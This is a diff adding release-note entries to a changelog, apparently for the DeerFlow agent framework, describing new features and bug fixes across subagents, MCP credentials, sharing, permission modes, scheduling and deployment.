+  12,000 characters; a rendered selection is rewritable only when its exact
+  source range is verifiable, and binary previews expose no text selections.
+  ([#8212])
+
+- **subagents:** `subagent_runtime.checkpoint_enabled` (default `false`) saves
+  checkpoint history for ordinary `task` delegates under a persistent parent
+  graph, in the same SQLite database as the parent. Each child execution
+  records a distinct non-root namespace with `deerflow_subagent_execution_id`
+  and `deerflow_subagent_name` metadata plus `deerflow_parent_run_id` and
+  `deerflow_subagent_tool_call_id` when available, while child messages stay
+  outside the parent transcript. Both `full` and `delta` checkpoint modes
+  work; nested sub-subagent dispatch and `batch_task` items are not recorded.
+  The history is evidence only — no recovery UI — and is not covered by
+  checkpoint retention, so deleting the thread is currently the only way to
+  reclaim it. Restart the Gateway after changing. ([#8265])
+
+- **frontend:** Sending a message pins the user's turn to the top of the
+  viewport, ChatGPT-style: the streamed reply grows downward below the reading
+  position instead of the viewport chasing the bottom. The virtual list grows
+  a flexible end spacer so the last row can actually reach the top, and the
+  spacer shrinks as the reply grows and collapses when the run finishes.
+  Scrolling down or the scroll-to-bottom button re-locks follow-the-bottom;
+  history pagination, thread switches and regenerates are excluded.
+  ([#8261])
+
+- **mcp:** A deployment HTTP MCP server can require per-agent credentials, and
+  administrators grant an OAuth `client_credentials` service account to
+  approved custom agents. Setting `agent_auth: true` on the server keeps tool
+  discovery on the static headers while every tool call requires a grant — the
+  default Lead, bootstrap runs and owners without a matching grant cannot call
+  its tools, and personal MCP connections cannot enable the mode. Grants live
+  in operator-owned `config.yaml` under `mcp_agent_auth` and pin a SHA-256
+  digest of the approved agent definition and SOUL text, so editing either
+  invalidates admission until re-approval. Durable subagent batches and
+  background MCP tasks store only nonsecret binding and definition references
+  and refuse a destination whose transport or URL changed; every call rechecks
+  the live grant, and a missing grant never falls back to user or server
+  credentials. ([#8242])
+
+- **sharing:** The Share action creates a revocable read-only snapshot of a
+  conversation instead of copying a private workspace URL the recipient cannot
+  open. The public `/share/{token}` page reads the frozen snapshot without
+  signing in — text, Markdown, CSV/TSV, images, PDF and static HTML (no
+  scripts or network) — and the transcript plus copied artifact bytes are
+  stored in SQLite/PostgreSQL behind a hash of the random capability token
+  (migration `0055_thread_shares`). Source edits cannot change an existing
+  share; revocation, expiry and source deletion stop subsequent reads, and
+  owners can revoke expired links to delete stored snapshot data. A signed-in
+  visitor can choose **Continue in my workspace** to import independent
+  history and files under their own permissions. ([#8211])
+
+- **frontend:** The message list mounts a scroll-to-bottom button. The
+  `ConversationScrollButton` component existed but was never mounted, so a conversation
+  scrolled up had no way back to the latest messages; it now sits in the Conversation
+  container with an accessible name from the new `common.scrollToBottom` locale key,
+  lifted above the subagent card wrapper's stacking context so a card scrolled under the
+  control cannot intercept its clicks.
+  ([#8205])
+
+- **goal:** IM channels get `/goal from-chat [hint]`, which composes the active goal from
+  the recent conversation instead of taking the command text literally.
+  `POST /api/threads/{thread_id}/goal/from-chat` synthesizes the objective from the thread
+  summary and recent agreement turns, preserving agreed constraints and the stopping
+  condition, and refuses while the thread is busy, a tool approval or human-input request
+  is pending, or there is too little context, returning structured
+  `no_context`/`unclear`/`synthesis_failed` outcomes that channels map to localized
+  replies. The save pins the checkpoint head the synthesis read, so a goal written during
+  synthesis answers `409 goal_changed` instead of silently clobbering it, model-use
+  authorization is enforced for the deployment default model before any context is sent,
+  and the saved objective is published as the turn's final message so every channel shows
+  it. The TUI explains that from-chat is not supported yet; the web input box still treats
+  it literally.
+  ([#8200])
+
+- **memory:** DeerMem's hybrid-v1 eviction supports opt-in capacity reservation per
+  category. `eviction_reserved_categories` (defaulting to `['correction']`, preserving
+  current behavior) keeps room for protected categories so core user-profile facts are not
+  starved out of memory as high-confidence conversational context accumulates, and
+  `eviction_decay_exempt_categories` excludes a category's facts from decay.
+  ([#8194])
+
+- **search:** Workspace search finds conversations and jumps to matching messages. Sidebar Search
+  (Cmd/Ctrl+K) matches conversation titles out of the box — `POST /api/threads/search` accepts an
+  optional `query` for trimmed, case-insensitive literal title matching — and visible user and
+  assistant message text, including code, through `POST /api/search`, which requires
+  `threads:read`, `runs:read` and the packaged `workspace-search` extension provider. Results show
+  matching excerpts; selecting a message opens its historical context with earlier/later
+  navigation and a Return to latest messages button. The provider's first search backfills
+  existing history and reports indexing progress.
+  ([#8032])
+
+- **opensandbox:** New opt-in `sandbox.secure_access` option (default `false`) forwards to
+  `SandboxSync.create` so OpenSandbox requires a per-sandbox endpoint token at the ingress
+  gateway and server proxy; the SDK attaches the returned endpoint header to execd and file
+  requests, so DeerFlow holds no token itself. A non-boolean value is rejected at provider
+  startup, so a quoted `"false"` cannot silently enable it.
+  ([#8162])
+
+- **task_tool:** Delegation validation now runs as a read-only preflight before any side
+  effect: the `context_mode`, host-Bash policy and `subagent_type` policy checks happen
+  before tool assembly, executor creation or background-task registration, and the subagent
+  catalog is resolved only after those guards pass. A rejected delegation returns
+  `status='failed'` with state unchanged, so the caller can retry the same call with
+  corrected arguments.
+  ([#8120])
+
+- **frontend:** File attachments recover from failures and artifact presentation improves.
+  Attachments show per-file ready, uploading, uploaded, failed and cancelled states; a failed
+  upload keeps its error detail and can be retried or removed without losing the draft or the
+  already-uploaded files. Sent attachments open in the right-hand artifact panel, single-file
+  downloads show preparation and retry feedback without duplicate requests, and public Showcase
+  files keep their standalone viewer. A new optional `deerflow-extension-office-preview` package
+  adds read-only XLSX, DOCX and PPTX readers through the `artifactPreviews` browser contribution,
+  with search, worksheet/page navigation, Word outlines and PowerPoint thumbnails; it requires
+  operator installation and is not enabled by a catalog entry alone.
+  ([#8009])
+
+- **summarization:** The built-in compaction prompt guides the summarizer to
+  preserve active user requirements, literal approval phrases, action conditions,
+  and explicit revisions. Explicit `summarization.summary_prompt` configurations
+  continue to take precedence. ([#8114])
+
+- **sandbox:** Short ranged `read_file` calls on uploaded and workspace files
+  display source line numbers when the result contains 1–40 lines and the
+  labeled view fits the output budget. ([#8109])
+
+- **projects:** Owner-scoped project memory with automatic-extraction, delete and
+  move-to-instructions controls. Project facts share DeerMem's extraction call
+  while remaining isolated from user facts. New shelf documents receive
+  best-effort summaries by default. ([#8117])
+
+- **hitl:** Optional Ask, Auto and Full tool-permission modes, independent of
+  reasoning mode. Auto uses a separate tool-free review call with an existing
+  model profile; uncertain or high-risk operations require a human. Cards show
+  complete arguments and support approve, reject, edit and exact-operation chat
+  grants with revocation. Root approvals survive restart through checkpoints;
+  interactive subagents wait through an owner-scoped channel with cancellation
+  and expiry. Mandatory deployment rules and account permissions apply in every
+  mode. Personal/platform MCP connections, policy and arguments bind approvals.
+  Disabled by default; see the configuration guide. `config_version` 66. ([#7979])
+
+- **hitl:** Optional Ask, Auto and Full tool-permission modes, independent of reasoning mode. Auto
+  uses a separate tool-free review call with an existing model profile; uncertain or high-risk
+  operations require a human. Cards show complete arguments and support approve, reject, edit and
+  exact-operation chat grants with revocation. Root approvals survive restart through checkpoints;
+  interactive subagents wait through an owner-scoped channel with cancellation and expiry.
+  Mandatory deployment rules and account permissions apply in every mode. Disabled by default;
+  `config_version` 66.
+  ([#8033])
+
+- **benchmarks:** New offline benchmark compares memory against project context (part of #7884).
+  `scripts/benchmark/context_memory_comparison` starts a disposable in-process Gateway with
+  SQLite, creates projects, shelf documents, threads and memory through the real API, and records
+  the messages a fixed model receives while DeerMem runs scripted extraction responses. The
+  report checks project-scoped isolation (including a fact rejected for scope), replacement and
+  deletion visibility in the original and a fresh control thread, and per-turn token estimates
+  for the `<memory>`, `<project>` and `<documents>` blocks in the actual requests; the exit code
+  is 1 when any behavioral check fails.
+  ([#8058])
+
+- **extensions:** Extension details show package-owned usage. The plugins listing carries each
+  package's `model_tools` and the documentation declared in its `deerflow-extension.json`, and the
+  Capability Center detail view renders the usage steps and optional documentation links;
+  installed copy takes precedence over the generated bundled snapshot. Documented backend
+  extensions with successful registrations get runtime-only descriptors without browser modules,
+  and launch links require actual enabled `pluginPages` registrations.
+  ([#8031])
+
+- **knowledge:** The WeKnora retrieval extension offers opt-in shared read-only
+  access for authenticated users, without maintaining a per-user allowlist.
+  Exact-user allowlists remain the default; shared access requires matching
+  host-verified identity and grants no management permissions. ([#7944])
+
+- **community:** New SpecStream `web_search` and `web_fetch` provider. Search returns
+  ranked results with a direct answer when the sources agree on one, and fetch
+  returns a page or document as markdown. ([#7968])
+
+- **subagents:** Durable batch items can wait for explicitly named prerequisites.
+  An optional, once-only lead-Agent follow-up completes a previously requested
+  summary or delivery after the batch ends, with persisted admission, cancellation
+  and authorization checks. Active Goals retain continuation ownership. ([#7839])
+
+- **extensions:** Versioned team file handoffs in the agent-teams extension. A
+  member executing a team request can call `register_team_artifact` on a file
+  under `/mnt/user-data/outputs/`, producing an immutable `artifact_id` and
+  numeric `version` whose bytes the host captures only after the producing
+  request ends successfully; saved versions attach to another member's task
+  through the `artifacts` argument of `send_member`, which imports the retained
+  bytes into the recipient's own uploads directory before its Agent runs,
+  verifying local and remote hashes under durable run admission (a conflict
+  ends with `stop_reason=artifact_conflict`). A **Team files** panel lists
+  pending, saved and failed versions with download and attach-to-next-task
+  selection, and `list_team_artifact`/`read_team_artifact` page and read
+  versions from any member conversation. The host contracts behind this ship as
+  extension API 0.2.11: `AgentRuns.import_artifact` (2 MiB content-addressed
+  import into an idle thread), `validate_artifact_source`, an optional
+  `expected_checkpoint_id` on `read_artifact`, and sandbox adapters declaring
+  their `artifact_root`. Limits: four declarations/attachments per task, 20
+  retained versions per team, 2 MiB per file and 64 MiB of file content per
+  owner. ([#7817])
+
+- **models:** Settings → Models gains **Fetch and add models** and searchable
+  chat model pickers. Administrators can read a connection's provider catalog
+  without changing configuration or exposing its key, search the returned IDs,
+  select visible results and test/add them — each selection still passes the
+  existing streaming tool-call probe before it is enabled, failures are
+  reported individually, and stop/retry preserves successful imports while
+  deduplicating by provider, endpoint, credential and model ID. Discovery uses
+  the provider's model-list endpoint (including Anthropic pagination), follows
+  no redirects, and caps reads at 20 seconds, 2 MiB and 2,000 model IDs across
+  20 pages, marking truncated catalogs. Chat model pickers search display
+  names, configured names, IDs and provider labels, with provider filtering and
+  favorites/recent groups whose eight recents are browser-local and
+  user-scoped. ([#7871])
+
+- **frontend:** New token usage dashboard at `/workspace/usage` over the
+  existing console APIs. It shows 7/30-day totals, daily buckets and
+  per-model counts from `GET /api/console/usage` (sending
+  `tz_offset_minutes`) plus a paginated run history from
+  `GET /api/console/runs`, and each run links to its thread, routing custom
+  assistant runs to that agent's chat. The sidebar entry requires
+  `runs:read`; memory-only storage reports 503 with an explanation of the
+  SQLite/PostgreSQL requirement, and failed requests never render as zeroes.
+  ([#7636])
+
+- **knowledge:** Optional knowledge center extension
+  (`deerflow-extension-knowledge-center`) adds an independently enabled
+  workspace page for authorized spaces: text, URL and file (up to 16 MiB)
+  ingestion plus document processing snapshots, over the existing knowledge
+  platform and management APIs, with no new permissions, parser or
+  authorization bypass. Contributed pages gain `context.requestBackend` for
+  `/api/extensions/` routes, and the Gateway answers 409 when a stale
+  `x-deerflow-plugin-viewer` header shows the signed-in account changed.
+  Retrieval works without the page; `enabled` defaults to false. ([#7518])
+
+- **chat:** Running Web chats offer Queue and Steer in the composer. Queue
+  waits for the next turn; Steer lets the main Agent handle updates while
+  native subagents pause and resume. Unconfirmed messages can be retried
+  after a Gateway restart. ([#7729])
+
+- **models:** Administrators can select StepFun in **Settings → Models** and
+  connect an ordinary StepFun API account with an API key and model ID.
+  ([#7988])
+
+- **extensions:** Configured agent middlewares accept `apply_to` (`both`,
+  `lead` or `subagent`, default `both`), so an `extensions.middlewares` entry
+  can load into only the lead-agent chain or only native subagent chains;
+  entries excluded by scope are not imported or constructed. ([#7661])
+
+- **subagents:** Native subagents can think. Per-agent overrides and custom
+  subagent definitions accept `thinking_enabled` and `reasoning_effort`;
+  native workers previously always ran with thinking disabled. The request is
+  resolved against the selected model's reasoning contract, an unsupported
+  combination fails agent creation with a model-specific message, and omitted
+  fields keep the model's defaults. ([#7668])
+
+### Changed
+
+- **checkpoint:** DeltaChannel deployments now require `langgraph-checkpoint`
+  4.3.0, SQLite saver 3.1.2, and Postgres saver 3.1.3, excluding versions that
+  could reorder parallel writes during replay or lose paged ancestor history.
+  The ordering and Postgres pagination contracts now fail on regression instead
+  of skipping. ([#8139])
+
+- **agents:** Runtime decisions are grounded in structured evidence instead of text heuristics.
+  Deferred MCP tool schemas are promoted only by an explicit `tool_search` selection, no longer by
+  configured keywords appearing in the user's message. LLM error classification reads provider
+  status and error codes instead of matching message text against busy/quota/auth/burst word
+  lists, and OpenAI transport errors keep their retry budgets. A scheduled-task trial dispatched
+  by chat phrases such as "run it now" is replaced by a `requires_user_action: "run_once_now"`
+  reply that points at the task card's Run once now button. Tool execution status is projected
+  into request-only JSON so it survives provider serialization, and receipt and skill conclusions
+  are no longer predetermined.
+  ([#7986])
+
+### Fixed
+
+- **agents:** A skipped or failed compaction no longer leaves a long thread
+  unable to call the model. Before a model request,
+  `ContextBudgetMiddleware` compares the request's approximate token count with
+  the model entry's declared `context_window` less room for the completion, and
+  trims only the outgoing request copy. It preserves system messages and the
+  current user turn, keeps tool-call/tool-result pairs together, shortens older
+  tool output before dropping old turns, and leaves checkpoints and displayed
+  history unchanged. If a provider still reports a context-overflow
+  400/413/422, `LLMErrorHandlingMiddleware` retries once against the provider's
+  stated limit (or a conservative fraction of the rejected request). ([#9099])
+
+- **knowledge:** A retrieval entry can no longer survive a budget cut without the evidence it
+  cites. A provider can declare a hit's required evidence with `RetrievalHit.depends_on` (unique
+  one-based positions of earlier hits), and the tool-output budget used to trim entries
+  independently, so a kept entry could lose the result behind its `Evidence: result [n]` line or
+  an inline citation's excerpt and source record. The formatter keeps the original numbering,
+  reserves space for the evidence line inside the per-hit budget, and omits a hit as a whole when
+  a dependency or a usable body cannot fit. A later budget now projects whole entries instead of
+  truncating bytes: a dependent entry stays visible only when all of its cited excerpts and
+  source records fit in the same output, entries that cannot fit even with every citation
+  destination removed are excluded first, and entries are reconsidered when cleanup frees space.
+  Inline citations whose evidence was omitted become plain labels, file-backed previews reserve
+  space for the `read_file` notice so replay re-projects the stored layout instead of re-cutting
+  it, the truncation marker uses leftover space, and oversized dependency-aware history is
+  projected off the async event loop. Other results keep the existing citation pruning.
+  ([#8631])
+
+- **scheduler:** Overlapping edits to a scheduled task can no longer apply a schedule validated
+  against stale state. A PATCH or chat edit read the task, validated the new cadence, deadline or
+  run cap against that snapshot, and wrote the update without rechecking, so a concurrent change
+  to the schedule, status, next occurrence or limits slipped in between and was silently
+  overwritten — overlapping edits could drop the `max_runs` cap a frequent conversation task still
+  needed. The repository now takes the task lock and re-compares `schedule_type`, `schedule_spec`,
+  `timezone`, `status`, `next_run_at`, `end_at` and `max_runs` against the validated snapshot,
+  rejecting the edit with a new `409 task_changed` error (resume included); the API guidance is to
+  reload the task and retry. A timing-only edit on a fresh-thread-per-run task also no longer
+  clears its selected thread.
+  ([#8870])
+
+- **scheduler:** An expired queue head no longer blocks its successor, and a launch can no longer
+  race the claim recovery that requeues it. When claiming work, the FIFO recheck still counted a
+  queued head whose queue timeout had passed as a live blocker even though batch selection skipped
+  it, so a successor chosen in one pass was rejected in the next; and a launch lease computed from
+  the scheduler's poll timestamp could run out during a slow poll or lock wait, before the Gateway
+  admitted the run, letting recovery requeue an occurrence that was still launching. Expired heads
+  are now excluded from the claim-time blocker (any running or launching occurrence still blocks
+  all waiting rows on its thread), lease expiry is computed inside the claim update on the
+  database wall clock, recovery rechecks expiry after locking the occurrence, and the Gateway
+  validates the occurrence's lease and attempt generation in the run-creation transaction, so a
+  delayed attempt yields to the current claim instead of launching on top of it.
+  ([#8849])
+
+- **skills:** The `music-generation` CLI validates `is_instrumental` before requesting a track.
+  Any truthy value used to become `True`, so a spec carrying the string `"false"` silently ordered
+  an instrumental song and dropped the lyrics. A non-boolean value now raises before submission, a
+  missing `MINIMAX_API_KEY` is reported on stderr with exit status `1` instead of being returned
+  as a success string, and SKILL.md documents that quoted values are rejected.
+  ([#8634])
+
+- **coordination:** Task grant expiry is judged on the database clock instead of the host clock.
+  Dispatch minted a grant's 24-hour `expires_at` with `time()` and every expiry check compared it
+  to the local clock, but one Gateway instance dispatches a coordination task while any instance
+  may admit its next run or recover it after a restart, so clock drift let a lagging instance
+  keep an expired grant alive and a fast instance hide a live task from recovery. Grants are now
+  minted from and compared against the database statement clock through a shared
+  `deerflow.persistence.clock.db_now` helper, matching the channel-lease behavior; the grant
+  lifetime is unchanged. ([#8633])
+
+- **mcp:** Durable MCP task control leases are judged by the database clock, not the poller's host
+  clock. Lease-expiry predicates and renewal assignments compared and wrote `lease_expires_at`
+  against the caller-supplied `now`, so a worker whose host clock ran ahead could steal a live
+  claim, and one that ran behind could renew a claim or commit a result after the database lease
+  had expired. PostgreSQL predicates and expiry assignments now use `clock_timestamp()` and SQLite
+  uses its database clock in the conditional writes (read after `BEGIN IMMEDIATE` for cancel
+  claims); the PostgreSQL task row is locked `FOR UPDATE` before the predicate, so waiting on
+  another writer cannot make an expired lease look live. The caller-supplied `now` remains the
+  scheduler timestamp for due times and activity metadata.
+  ([#8489])
+
+- **setup:** The setup wizard no longer offers the retired `claude-sonnet-4-5` preset for
+  Anthropic, so a fresh setup cannot configure a model the provider no longer serves. The
+  remaining choices are `claude-sonnet-5-5` (the default) and `claude-opus-4-5`. ([#8884])
+
+- **workspace:** Retargeted symlinks no longer disappear from workspace-change diffs. Symlink
+  snapshots never populate `sha256`, so the comparison fell through to size and mtime, and a
+  retargeted link — or a swap between a regular file and a symlink — was reported as unchanged
+  whenever those happened to match. Link status and target are now compared before the size/mtime
+  fallback: a symlink's content is its target, so an identical target is still unchanged, and when
+  neither snapshot records a target, the metadata comparison still detects a recreated link.
+  ([#8630])
+
+- **threads:** Attachment directories keep thread IDs that differ only in case separate.
+  User-scoped thread data lived at `users/<owner>/threads/<thread_id>/`, and on a case-insensitive
+  filesystem two IDs differing only in case resolved to one directory, so the threads shared and
+  could overwrite each other's uploads, workspace and outputs. Lowercase IDs keep their directory
+  name, while an ID containing uppercase letters maps to `~` plus its hex-encoded bytes; clients
+  keep using the original ID in requests and links. On startup with a persistent database the
+  Gateway renames existing directories to the new spelling, preserving unmatched or ambiguous
+  directories under `users/<owner>/threads/.attachment-recovery/` for manual recovery; stored
+  host paths are translated before the filesystem folds their case, including on tool resume,
+  and the provisioner applies the same naming to hostPath and PVC sub-paths. Stop Gateway
+  workers and sandboxes before upgrading and restart sandboxes afterwards to refresh their
+  mounts; `database.backend: memory` deployments skip the upgrade and migrate offline with the
+  `directory_upgrade` helpers. ([#8829])
+
+- **slack:** Rate-limited Slack attachment uploads are retried instead of dropped.
+  `files_upload_v2` transfers the bytes with urllib directly, so a `429` arrived as a bare
+  `HTTPError` without the `.response` attribute the `chat.postMessage` retry loop inspects, and the
+  upload gave up after one attempt. Attachment uploads now make up to three attempts honoring
+  `Retry-After` — up to 15 seconds, a longer hint stops delivery of that file — and retry only a
+  confirmed `429`, because a lost response from `completeUploadExternal` can follow an
+  already-shared file. The attachment's bytes are read once before the retries, so a sandbox
+  replacing the file during backoff cannot change what is uploaded.
+  ([#8854])
+
+- **firecrawl:** The Firecrawl client is constructed off the event loop. `web_search` and
+  `web_fetch` built `AsyncFirecrawlApp` on the caller's loop before every request, loading the TLS
+  trust store and stalling every concurrent run, and cancelling mid-construction leaked the client
+  it had already built. Construction now runs in a worker thread shielded from cancellation; a
+  cancelled call still closes a finished client, and the cleanup itself survives repeated
+  cancellation.
+  ([#8822])
+
+- **skills:** Duplicate keys in `SKILL.md` frontmatter are rejected instead of silently resolving
+  to the last value. PyYAML's default loader overwrote earlier occurrences at both review time and
+  runtime skill load, so a skill carrying two `description:` keys validated cleanly and ran with
+  whichever copy loaded last. A shared `load_skill_frontmatter` loader now raises `found duplicate
+  key ...`, validates mappings before YAML merge-key (`<<`) flattening so merge sources are
+  checked too, and rejects recursive merge references; the runtime parser surfaces the failure as
+  a load diagnostic.
+  ([#8748])
+
+- **mcp:** A successful MCP tool result keeps an empty embedded binary resource instead of dropping
+  it. The conversion described zero-byte payloads only on error results, so a non-error blob
+  resource with no bytes produced no content block and the model never saw that part of the result;
+  it now becomes an `Empty resource (<MIME type>)` text notice. When such notices are the only
+  content, structured JSON output is still projected alongside them; non-empty resources keep their
+  file or image blocks, and server-reported errors keep their existing empty-payload handling.
+  ([#8739])
+
+- **scheduler:** A one-time task stored with an hour-only UTC offset
+  (`2026-12-12T09:30:00+08`) could show an invalid or wrong time in the Web task summary and
+  editor. The frontend passed
+  offset-bearing timestamps to the browser's date parser unchanged, and a parser that requires
+  explicit offset minutes rejects them; comma fractions (`09:30,5`), omitted seconds, a lowercase
+  `t` separator and hour-precision times (`09+08`) hit the same gap. The parser now expands
+  hour-only offsets to `±HH:00`, pads hour-precision times with zero minutes and seconds, and
+  accepts comma fractions, so every stored spelling renders the same instant as its `±HH:00`
+  equivalent, and opening the editor preserves the original stored spelling.
+  ([#8659])
+
+- **scripts:** `make dev` and `make start` resolve an explicit `DEER_FLOW_CONFIG_PATH` relative to
+  `backend/`, where the Gateway runs. The launcher checked the selector against the checkout root,
+  so a relative value such as `DEER_FLOW_CONFIG_PATH=custom.yaml` named `backend/custom.yaml` once
+  the Gateway started but failed the launcher's config check at the root; an explicit selector is
+  now resolved from `backend/`, and a missing file is rejected up front with the checked directory
+  named. The Python probed for `uv` extras detection is resolved to an absolute path before the
+  directory change, so extras detection keeps working with relative `PATH` entries and resolves the
+  same config selector the Gateway does.
+  ([#8813])
+
+- **agents:** Todo completion reminders are scoped per embedded thread and run. The suppression
+  key was the thread and run IDs from `runtime.context` with a `default` fallback for both, and
+  an embedded graph supplies its thread through `configurable.thread_id` with no thread or run in
+  runtime context, so every SDK run shared the (`default`, `default`) key and one run could drain
+  another thread's completion reminder. The thread now resolves from LangGraph config and the run
+  from `Runtime.execution_info`; a direct `create_agent` graph that leaves the run ID unset
+  anchors each invocation to its RunControl token, released in `after_agent`, and the standalone
+  `default` fallback still applies. ([#8802])
+
+- **search:** Concurrent workspace index refreshes no longer publish duplicate message hits on
+  PostgreSQL. Independent Gateway processes sharing the index replaced a thread's documents and
+  only then upserted its revision, so two interleaved refreshes each published a projection and
+  searches returned the same message more than once. A refresh now claims the revision row with
+  a conditional upsert before replacing the documents, so a concurrent publisher waits and can
+  reuse the committed revision, and stale-entry cleanup is guarded by the observed revision.
+  Legacy PostgreSQL revisions are rebuilt on each user's first message search after the
+  upgrade, and Gateways sharing an index must be stopped and restarted together across this
+  change: mixed versions can deadlock refreshes and repeatedly rebuild the same index.
+  ([#8790])
+
+- **ppt-generation:** The `ppt-generation` composition script reports failures with a nonzero exit
+  status. A missing slide image came back as an `Error: ...` string that a caller could mistake
+  for the output path, and every other composition failure printed to stdout while the process
+  exited `0`, so the agent could present a presentation that was never written. A missing slide
+  now raises `FileNotFoundError`, CLI failures go to stderr with exit status `1` — matching the
+  chart and image CLIs — and SKILL.md documents the contract.
+  ([#8761])
+
+- **helm:** The Ingress and post-install notes target the port configured at `nginx.service.port`.
+  Both were hard-coded to `2026`, so a custom port left the Ingress routing to a nonexistent
+  Service port and the notes printed the wrong port-forward command; the Ingress now targets the
+  Service's named `http` port, and the notes and README derive the port from the configured value.
+  ([#8763])
+
+- **helm:** The `skills.configMap` chart option can actually deliver skills. A ConfigMap volume
+  without `items` mounts every key flat into `/app/skills`, and ConfigMap keys cannot contain `/`,
+  while DeerFlow only loads skills from directories such as `public/<name>/SKILL.md`, so no
+  ConfigMap could ever provide one. A new `skills.configMapItems` list (default `[]`) is passed to
+  the volume as `items`, mapping each key to a path; without it the rendered volume is unchanged.
+  ([#8777])
+
+- **deploy:** `make up` mounts the runtime paths the selected env file defines.
+  `docker-compose.yaml` interpolates `DEER_FLOW_HOME`, `DEER_FLOW_CONFIG_PATH` and
+  `DEER_FLOW_EXTENSIONS_CONFIG_PATH` into the Gateway's bind mounts and its header says they can be
+  set in `.env`, but `deploy.sh` exported a checkout default for each key the shell did not set,
+  and a shell variable outranks `--env-file`: the stack mounted the checkout's config, extensions
+  file and home, generated secrets there, and detected the sandbox mode from an example-seeded
+  config, while a direct `--env-file` run used the operator's paths. Each path is now the shell
+  value, else the value Compose resolves from the selected env file (read through a JSON stub
+  render, so every dotenv form Compose accepts works), else the default, exported absolute with
+  relative paths rooted at the checkout. Literal `$` characters and escapes in env-file paths
+  survive the probe, and `make down` resolves the same paths without preparing them.
+  ([#8807])
+
+- **gateway:** `/runs/wait` cancels its run when the client disconnects. The thread-scoped and
+  stateless wait routes polled `request.is_disconnected()` after each bridge event, but behind
+  the Gateway's `BaseHTTPMiddleware` stack (`AuthMiddleware`, `CSRFMiddleware`) that peek never
+  sees `http.disconnect`, so `on_disconnect=cancel` (the default) never fired: the abandoned
+  run kept going, the thread stayed busy, and a retry on the same thread got `409` until the
+  run finished. `wait_for_run_completion` now consumes the bridge in one task and blocks on the
+  request's receive channel in another, the first to finish deciding; only the request that
+  created the run may cancel it, `on_disconnect=continue` still leaves it running, a run that
+  reaches `END` first is never cancelled, and a retry that reuses an earlier admission never
+  interrupts the original. ([#8792])
+
+- **models:** The native Gemini setup preset is refreshed for current models. The wizard's Google
+  Gemini provider now defaults to `gemini-3.8-flash` (previously `gemini-2.5-pro`, with
+  `gemini-2.0-flash` as the alternative) and generates the profile with the standard
+  `api_key: $GEMINI_API_KEY` field instead of the legacy `gemini_api_key` spelling, and the model
+  ID prompt accepts any other Gemini model. Requests to Gemini 3.8 Flash through
+  `langchain_google_genai:ChatGoogleGenerativeAI` no longer carry the sampling parameters and
+  candidate count the model does not support, and tool results echo Gemini's function-call IDs so
+  each result binds back to the call that requested it; the harness now requires
+  `langchain-google-genai>=4.2.4`, the version that preserves the provider's call ID in LangChain
+  messages.
+  ([#8787])
+
+- **runtime:** A delayed stream cleanup no longer retires a stream recreated under the same run.
+  `cleanup` slept through its grace delay first and then retired whatever the registry held for the
+  run, so a run whose stream was cleaned up and recreated during the delay had its replacement
+  stream wiped — events cleared, readers woken — by the stale timer. The cleanup now resolves its
+  target before waiting and retires only that captured generation, leaving a replacement stream and
+  its replay intact. ([#8784])
+
+- **frontend:** Long artifact filenames no longer crowd out the preview controls in a narrow
+  artifact panel. A long filename overflowed the header's single row — the mobile sheet leaves
+  about 280px for the card — crowding the source/preview toggle and the action buttons. The
+  header now wraps the controls below the file name, draft previews display the full name
+  across as many lines as needed, the saved-file selector wraps long names to fit the screen,
+  and hovering the closed selector reveals the full name of the selected file. ([#8793])
+
+- **docker:** `make docker-start` hands the root `.env`'s `PROVISIONER_API_KEY` to Compose. The
+  launcher ran Compose from `docker/` without `--env-file`, so the provisioner and Gateway
+  `environment:` entries interpolated the key from the shell alone and overrode the value
+  `env_file` loaded from `.env` with an empty string; in provisioner mode the provisioner then
+  answered 401 to every `/api/*` request unless the key happened to be exported in the shell. The
+  launcher now exports the key from `.env` along with its other pass-through keys and resolves
+  each value the way Compose itself would — quotes, comments, `export` lines, dollar signs and
+  escaped whitespace included — keeping a value exported in the shell first; the docs no longer
+  describe the key as optional. ([#8785])
+
+- **subagents:** Durable `batch_task` submissions are keyed by the model message that issued
+  them. The idempotency key was `run_id` (or thread ID) plus the tool-call ID, so a provider that
+  reuses a tool-call ID across responses made a genuinely new dispatch collide with a stored
+  batch and be silently deduplicated into it, while a checkpoint replay of the same call could
+  not be told apart from different work. The key is now a `batch-v1:` digest of the thread ID,
+  thread incarnation, originating AI message ID and tool-call ID, and the stored execution spec
+  carries a digest of the requested work. Replaying the same call with the same request returns
+  the stored batch ID and status, and replaying it with different work returns a submission
+  conflict; a call whose tool-call ID matches an older batch on the same thread also reports a
+  conflict, because the legacy record cannot identify the model response that submitted it. A new
+  batch's receipt counts its items as pending, with the item rows flushed before the counts are
+  read. ([#8799])
+
+- **runtime:** Stream operations are fenced while the stream bridge closes. During `close()`, a
+  producer or subscriber arriving mid-drain was still admitted: `publish` recreated the stream that
+  cleanup had just removed, so events written during shutdown landed in a stream no consumer would
+  read, and a subscription could attach to a stream being drained. `publish`, `publish_end`,
+  new-stream creation and `subscribe` now raise `RuntimeError("Stream bridge is closing")` while a
+  close is active, on both the memory and Redis bridges; overlapping closes keep the fence until
+  the last drain finishes, a cancelled close releases it so a retry can run, and the bridge stays
+  reusable after `close()` returns. ([#8379])
+
+- **runtime:** Memory stream event IDs stay ordered when the system clock steps backwards. An event
+  ID pairs a wall-clock timestamp with a per-run sequence, so a clock rollback between two
+  publishes of one run lowered the timestamp component and left replay cursors comparing IDs that
+  no longer followed publish order. Each run's stream now clamps the timestamp to its most recent
+  publish, so IDs keep increasing across a rollback and replay resumes at the right event.
+  ([#8771])
+
+- **gateway:** The projects trash sweep no longer deletes live documents recorded by another
+  SQLite database. The retention sweep's storage reconciliation walked every `documents/` tree
+  under the data directory and removed unreferenced files older than 24 hours, so a fresh or
+  older database sharing that directory — whose rows the connected database cannot see — had
+  its published originals and converted copies collected as orphans. Reconciliation now scans
+  only shelves the connected database knows, including shelves a restore left behind from a
+  deleted project, never descends into a document's UUID directory without a row, collects
+  abandoned `.staging` uploads even for deleted projects, and skips symlinked trees. A failed
+  post-restore merge cleanup logs the discarded copy's `user_id` and `stored_relpath` for
+  manual removal, since no sweep backstop collects it anymore. ([#8801])
+
+- **artifacts:** `view_image` reports a missing or unreadable image as a tool error, so the
+  artifact registry no longer lists an image that is not there. The "Image file not found"
+  reply and image-metadata failures were sent as successful tool results, so artifact capture
+  read the diagnostic and registered the path as an available artifact that survived checkpoints
+  and compaction. Missing images, images removed between the metadata lookup and the read, and
+  local stat failures now return `status="error"` results that keep the sanitized diagnostic
+  text, and the graph skips the image before and after compaction. ([#8796])
+
